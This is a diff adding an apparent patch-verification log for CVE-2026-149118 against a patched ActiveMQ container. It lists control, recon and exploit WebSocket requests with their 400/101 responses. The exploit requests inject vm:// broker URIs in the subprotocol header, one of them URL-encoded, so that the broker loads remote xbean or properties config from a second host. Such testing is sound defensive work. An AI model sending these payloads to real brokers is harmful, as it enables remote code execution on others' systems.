@@ -1,0 +1,161 @@
+CVE-2026-149118 victim matrix - arm patched (10.20.0.226:8197, docker.io/apache/activemq:6.4.1)
+captured 2026-12-31T01:56:38Z
+
+=== control-no-upgrade (control)
+--- raw: HTTP/1.1 200 OK (0 bytes, sha256 e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855) expected 200 on patched
+  (empty)
+
+=== control-whitelist-stomp (control)
+GET / HTTP/1.1
+  GET / HTTP/1.1
+  Host: 10.20.0.226:8197
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Version: 13
+  Sec-WebSocket-Key: egQ4LYiQMrTDv4OBUxqK7w==
+  Sec-WebSocket-Protocol: v12.stomp
+--- raw: HTTP/1.1 101 Switching Protocols (0 bytes, sha256 e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855) expected 101 on patched
+  (empty)
+
+=== control-whitelist-mqtt (control)
+GET / HTTP/1.1
+  GET / HTTP/1.1
+  Host: 10.20.0.226:8197
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Version: 13
+  Sec-WebSocket-Key: pBnqkYgvhOh85D6Anfho3Q==
+  Sec-WebSocket-Protocol: mqtt
+--- raw: HTTP/1.1 101 Switching Protocols (0 bytes, sha256 e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855) expected 101 on patched
+  (empty)
+
+=== control-whitelist-amqp (control)
+GET / HTTP/1.1
+  GET / HTTP/1.1
+  Host: 10.20.0.226:8197
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Version: 13
+  Sec-WebSocket-Key: 8dyg8ad4VxsprCYYhBwyxA==
+  Sec-WebSocket-Protocol: AMQP
+--- raw: HTTP/1.1 400 Bad Request (418 bytes, sha256 7f1c453eea4475f21649fa0b819e1080c56f5ca8ba0818836c584229d4931f30) expected 400 on patched
+  <html>
+  <head>
+  <meta http-equiv="Content-Type" content="text/html;charset=ISO-8859-1"/>
+  <title>Error 400 Unsupported WebSocket subprotocol</title>
+  </head>
+  <body>
+  <h2>HTTP ERROR 400 Unsupported WebSocket subprotocol</h2>
+  <table>
+  <tr><th>URI:</th><td>http://10.20.0.226:8197/</td></tr>
+  <tr><th>STATUS:</th><td>400</td></tr>
+  <tr><th>MESSAGE:</th><td>Unsupported WebSocket subprotocol</td></tr>
+  </table>
+  
+  </body>
+  </html>
+
+=== recon-random-subprotocol (recon)
+GET / HTTP/1.1
+  GET / HTTP/1.1
+  Host: 10.20.0.226:8197
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Version: 13
+  Sec-WebSocket-Key: tYrM7AIoDjs6mRGO56Bg8A==
+  Sec-WebSocket-Protocol: x-check-015525
+--- raw: HTTP/1.1 400 Bad Request (418 bytes, sha256 7f1c453eea4475f21649fa0b819e1080c56f5ca8ba0818836c584229d4931f30) expected 400 on patched
+  <html>
+  <head>
+  <meta http-equiv="Content-Type" content="text/html;charset=ISO-8859-1"/>
+  <title>Error 400 Unsupported WebSocket subprotocol</title>
+  </head>
+  <body>
+  <h2>HTTP ERROR 400 Unsupported WebSocket subprotocol</h2>
+  <table>
+  <tr><th>URI:</th><td>http://10.20.0.226:8197/</td></tr>
+  <tr><th>STATUS:</th><td>400</td></tr>
+  <tr><th>MESSAGE:</th><td>Unsupported WebSocket subprotocol</td></tr>
+  </table>
+  
+  </body>
+  </html>
+
+=== exploit-properties (properties)
+GET / HTTP/1.1
+  GET / HTTP/1.1
+  Host: 10.20.0.226:8197
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Version: 13
+  Sec-WebSocket-Key: jQzOEpvpgdWPJ+zp6KXIUQ==
+  Sec-WebSocket-Protocol: vm://cfg-015525?brokerConfig=properties:http://10.20.1.148:8098/broker.properties#
+--- raw: HTTP/1.1 400 Bad Request (418 bytes, sha256 7f1c453eea4475f21649fa0b819e1080c56f5ca8ba0818836c584229d4931f30) expected 400 on patched
+  <html>
+  <head>
+  <meta http-equiv="Content-Type" content="text/html;charset=ISO-8859-1"/>
+  <title>Error 400 Unsupported WebSocket subprotocol</title>
+  </head>
+  <body>
+  <h2>HTTP ERROR 400 Unsupported WebSocket subprotocol</h2>
+  <table>
+  <tr><th>URI:</th><td>http://10.20.0.226:8197/</td></tr>
+  <tr><th>STATUS:</th><td>400</td></tr>
+  <tr><th>MESSAGE:</th><td>Unsupported WebSocket subprotocol</td></tr>
+  </table>
+  
+  </body>
+  </html>
+
+=== exploit-xbean (xbean)
+GET / HTTP/1.1
+  GET / HTTP/1.1
+  Host: 10.20.0.226:8197
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Version: 13
+  Sec-WebSocket-Key: pRSIRDrHrP/KJM9grPMf1Q==
+  Sec-WebSocket-Protocol: vm://xbean-015525?brokerConfig=xbean:http://10.20.1.148:8098/broker.xml#
+--- raw: HTTP/1.1 400 Bad Request (418 bytes, sha256 7f1c453eea4475f21649fa0b819e1080c56f5ca8ba0818836c584229d4931f30) expected 400 on patched
+  <html>
+  <head>
+  <meta http-equiv="Content-Type" content="text/html;charset=ISO-8859-1"/>
+  <title>Error 400 Unsupported WebSocket subprotocol</title>
+  </head>
+  <body>
+  <h2>HTTP ERROR 400 Unsupported WebSocket subprotocol</h2>
+  <table>
+  <tr><th>URI:</th><td>http://10.20.0.226:8197/</td></tr>
+  <tr><th>STATUS:</th><td>400</td></tr>
+  <tr><th>MESSAGE:</th><td>Unsupported WebSocket subprotocol</td></tr>
+  </table>
+  
+  </body>
+  </html>
+
+=== exploit-xbean-encoded (xbean)
+GET / HTTP/1.1
+  GET / HTTP/1.1
+  Host: 10.20.0.226:8197
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Version: 13
+  Sec-WebSocket-Key: gUQ4m6LVngPbvOKdq1Ky3A==
+  Sec-WebSocket-Protocol: vm%3A%2F%2Fx%bf%3FbrokerConfig%3Dxbean%3Ahttp://10.20.1.148:8098/broker.xml#
+--- raw: HTTP/1.1 400 Bad Request (418 bytes, sha256 7f1c453eea4475f21649fa0b819e1080c56f5ca8ba0818836c584229d4931f30) expected 400 on patched
+  <html>
+  <head>
+  <meta http-equiv="Content-Type" content="text/html;charset=ISO-8859-1"/>
+  <title>Error 400 Unsupported WebSocket subprotocol</title>
+  </head>
+  <body>
+  <h2>HTTP ERROR 400 Unsupported WebSocket subprotocol</h2>
+  <table>
+  <tr><th>URI:</th><td>http://10.20.0.226:8197/</td></tr>
+  <tr><th>STATUS:</th><td>400</td></tr>
+  <tr><th>MESSAGE:</th><td>Unsupported WebSocket subprotocol</td></tr>
+  </table>
+  
+  </body>
+  </html>
+
